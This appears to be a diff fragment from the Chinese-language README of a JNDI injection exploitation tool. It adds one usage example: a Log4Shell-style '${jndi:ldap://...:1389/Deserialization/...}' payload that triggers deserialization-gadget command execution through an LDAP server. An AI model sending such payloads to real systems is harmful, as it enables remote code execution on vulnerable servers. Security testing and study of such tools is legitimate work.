@@ -451,6 +451,12 @@ WF ：Write File - 通过 FileOutputStream.write() 来写入文件，使用命�
 }}
  ```
 
+```
+{{url
+  (${jndi:ldap://0.0.0.0:1389/Deserialization/[GadgetType]/command/cmd#-a -o})
+}}
+ ```
+
 * 效果图
 
 ![](https://gallery-1304405887.cos.ap-nanjing.myqcloud.com/markdownimage.png)
